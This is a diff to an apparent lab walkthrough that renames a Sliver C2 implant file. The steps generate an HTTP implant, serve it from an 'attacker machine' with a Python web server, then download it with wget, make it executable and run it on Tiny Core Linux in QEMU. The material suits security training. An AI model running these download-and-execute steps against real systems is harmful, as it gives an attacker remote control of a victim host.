@@ -25,21 +25,21 @@ Launch sliver on attacker machine > start http listener > generate http payload:
 `sudo systemctl start sliver`  
 `sliver`  
 `http`  
-`generate --os linux --arch 386 --format elf --http <listener IP address>:80 --save implant.elf`  
+`generate --os linux --arch 386 --format elf --http <listener IP address>:80 --save example.elf`  
 
 <img width="396" height="54" alt="image" src="https://github.com/user-attachments/assets/2facc3fe-77c4-4130-b9d2-ac1ca46850cc" />
 
   
 ### Step 5: Start python web server on attacker machine to host Sliver payload
 On attacker machine, start python web server:  
-`cd to Sliver folder`  
+`cd to folder holding example.elf`  
 `python3 -m http.server 8080`
   
   
 ### Step 6: Infiltrate & execute Sliver payload to Tiny Core Linux in Qemu
 On Tiny Core Linux in Qemu:  
-`wget http://<attacker IP>:8080/implant.elf`
-`chmod +x implant.elf`  
-`./implant.elf`
+`wget http://<attacker IP>:8080/example.elf`  
+`chmod +x example.elf`  
+`./example.elf`  
   
 <img width="421" height="67" alt="image" src="https://github.com/user-attachments/assets/d2069ce0-e620-4352-949e-da01b6e1fc6e" />
